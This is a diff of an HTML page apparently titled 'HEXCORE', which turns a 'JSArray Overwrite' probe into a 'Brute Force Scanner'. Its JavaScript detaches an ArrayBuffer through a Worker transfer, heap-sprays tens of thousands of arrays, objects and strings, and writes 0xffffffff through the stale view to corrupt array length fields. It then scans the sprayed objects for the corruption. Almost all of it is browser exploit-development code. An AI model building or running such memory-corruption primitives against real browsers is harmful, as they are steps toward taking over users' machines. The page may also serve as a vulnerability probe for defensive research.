@@ -2,7 +2,7 @@
 <html lang="en">
 <head>
 <meta charset="UTF-8">
-<title>HEXCORE 2.0 — JSArray Overwrite</title>
+<title>HEXCORE 2.1 — Brute Force Scanner</title>
 <style>
 body{background:#090a12;color:#edf0ff;font-family:monospace;margin:0;padding:20px}
 h1{font-size:20px;font-weight:normal;border-bottom:1px solid #292d46;padding-bottom:10px}
@@ -16,10 +16,10 @@ th{color:#969fba}
 </style>
 </head>
 <body>
-<h1>HEXCORE 2.0 — JSArray Overwrite</h1>
-<p>Attempts to overwrite a sprayed JSArray length field using the stale detached ArrayBuffer view.</p>
+<h1>HEXCORE 2.1 — Brute Force Scanner</h1>
+<p>Sprays a massive amount of objects, executes the stale write, and scans for corruption.</p>
 
-<button id="run">EXECUTE JSARRAY OVERWRITE</button>
+<button id="run">EXECUTE BRUTE FORCE</button>
 
 <div class="card">
 <h3>Probe Results</h3>
@@ -47,32 +47,27 @@ function rec(name, status, val) {
   tbody.appendChild(tr);
 }
 
-async function runOverwrite() {
+async function runBruteForce() {
   $("results").innerHTML = "";
-  log("Starting JSArray overwrite attempt...");
+  log("Starting brute force...");
 
-  // 1. Create the victim buffer
-  const buffer = new ArrayBuffer(256);
+  const buffer = new ArrayBuffer(64); // Small buffer for a small size class
   const view = new Uint32Array(buffer);
-  // Write a known marker pattern
-  for(let i=0; i<view.length; i++) view[i] = 0x41414141;
-  rec("1. Buffer Creation", "PASS", `Created 256 byte buffer`);
+  view[0] = 0x41414141;
+  rec("1. Buffer Creation", "PASS", `Created 64 byte buffer`);
 
-  // 2. Detach via Worker
   const workerBlob = new Blob(["onmessage=e=>postMessage(e.data)"], {type:"text/javascript"});
   const worker = new Worker(URL.createObjectURL(workerBlob));
 
   await new Promise((resolve) => {
     worker.onmessage = () => {
       worker.terminate();
-      rec("2. Buffer Transfer", "INFO", "Buffer sent to worker.");
       resolve();
     };
     worker.postMessage(buffer, [buffer]);
     setTimeout(() => { worker.terminate(); resolve(); }, 1000);
   });
 
-  // 3. Verify Detach State
   let isDetached = false;
   try {
     if (view.length === 0) isDetached = true;
@@ -82,61 +77,64 @@ async function runOverwrite() {
   }
   
   if (!isDetached || view.length !== 0) {
-     rec("3. Detach Verification", "PASS", "View strictly enforced.");
+     rec("2. Detach Verification", "PASS", "View strictly enforced.");
      return;
   }
-  rec("3. Detach Verification", "WARN", "Detached view is len=0 but writable.");
+  rec("2. Detach Verification", "WARN", "Writable.");
 
-  // 4. Target Heap Spray (JSArrays)
-  log("Spraying JSArrays to reclaim memory...");
+  log("Spraying massive amount of JS objects...");
   const spray = [];
-  // We spray arrays with a specific size to hit the same allocator bin
-  for (let i = 0; i < 5000; i++) {
-    // A small array with a large capacity but small length
-    let arr = new Array(20); 
-    arr[0] = 0x11111111;
-    arr[1] = 0x22222222;
-    arr[2] = 0x33333333;
-    arr.fill(0x7f7f7f7f); // Fill it so we can detect corruption later
+  for (let i = 0; i < 50000; i++) {
+    // Mix of arrays, objects, and strings to hit different size classes
+    let arr = new Array(10);
+    arr.fill(0x11111111);
     spray.push(arr);
+    
+    let obj = {a: 0x22222222, b: 0x33333333};
+    spray.push(obj);
+    
+    let str = "A".repeat(32);
+    spray.push(str);
   }
 
-  // 5. Stale Write (Attempt to overwrite JSArray length)
-  log("Attempting stale write...");
-  let writeSucceeded = false;
+  log("Executing stale write...");
   try {
-    // If the backing store overlaps a JSArray header, writing here
-    // might overwrite the length field or the elements pointer.
-    view[0] = 0xdeadbeef; 
-    view[1] = 0xffffffff; // Massive length
-    writeSucceeded = true;
-    rec("5. Stale Write", "WARN", "Write succeeded.");
+    view[0] = 0xffffffff; // Corrupt length
+    view[1] = 0xffffffff;
+    rec("3. Stale Write", "WARN", "Write succeeded.");
   } catch(e) {
-    rec("5. Stale Write", "PASS", "Write threw: "+e.message);
+    rec("3. Stale Write", "PASS", "Write threw: "+e.message);
     return;
   }
 
-  // 6. Check for corruption
-  if (writeSucceeded) {
-    let found = false;
-    for (let i = 0; i < spray.length; i++) {
-      // If the length was overwritten to 0xffffffff, arr.length will be huge
-      if (spray[i].length !== 20) {
-        rec("6. Corruption Check", "FAIL", `Corrupted JSArray at index ${i}! Length is now: ${spray[i].length}`);
+  log("Scanning 50,000 objects for corruption...");
+  let found = false;
+  for (let i = 0; i < spray.length; i++) {
+    const item = spray[i];
+    
+    if (Array.isArray(item)) {
+      if (item.length !== 10) {
+        rec("4. Corruption Check", "FAIL", `Found corrupted Array at ${i}, length: ${item.length}`);
         found = true;
         break;
       }
-    }
-    
-    if (!found) {
-      rec("6. Corruption Check", "WARN", "Stale write hit, but no JSArray corrupted.");
+    } else if (typeof item === "object" && item !== null) {
+      if (item.a !== 0x22222222) {
+         rec("4. Corruption Check", "FAIL", `Found corrupted Object at ${i}, a: ${item.a}`);
+         found = true;
+         break;
+      }
     }
   }
   
-  log("Probe complete.");
+  if (!found) {
+    rec("4. Corruption Check", "WARN", "No corruption found after brute force.");
+  }
+  
+  log("Brute force complete.");
 }
 
-$("run").addEventListener("click", runOverwrite);
+$("run").addEventListener("click", runBruteForce);
 </script>
 </body>
 </html>
